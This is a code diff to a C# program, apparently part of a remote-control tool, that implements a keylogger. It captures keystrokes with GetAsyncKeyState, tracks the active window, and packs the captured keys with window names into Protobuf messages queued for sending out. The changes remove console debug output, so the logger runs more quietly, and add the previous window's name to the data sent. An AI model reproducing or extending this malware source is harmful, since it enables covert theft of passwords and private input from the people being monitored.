@@ -431,6 +431,7 @@ namespace SystemControl
             string buffer = "";
             string LastWindowName = "";
             string CurrentWindowName = "";
+            string SendWindowName = "";
             ProtobufMessage message;
             message.ProtobufType = "KeyLoggerOutput";
             //SharedBool ableToSend = new SharedBool();
@@ -443,9 +444,7 @@ namespace SystemControl
                     {
                         if (ableToSend.Value)
                         {
-                            Console.WriteLine("Sending KeyLog Data");
-                            Console.WriteLine(buffer);
-                            message.ProtobufData = new UsingProtobuf.KeyLoggerOutputt(condition, "KeyLog()", buffer).ToByteArray();
+                            message.ProtobufData = new UsingProtobuf.KeyLoggerOutputt(condition, "KeyLog()", SendWindowName, buffer).ToByteArray();
                             messages.Add(message);
                             buffer = "";
                             ableToSend.Value = false;
@@ -466,7 +465,6 @@ namespace SystemControl
                     int keyState = GetAsyncKeyState(i);
                     if (keyState == 1 || keyState == -32767 || keyState == 32769)
                     {
-                        Console.WriteLine(keys[i]);
                         buffer += keys[i];
                         break;
                     }
@@ -476,6 +474,7 @@ namespace SystemControl
                     lock (Record)
                     {
                         buffer += $"[Switched To a new Window Called {CurrentWindowName}]";
+                        SendWindowName = LastWindowName;
                         ableToSend.Value = true;
                         Thread.Sleep(30);
                     }
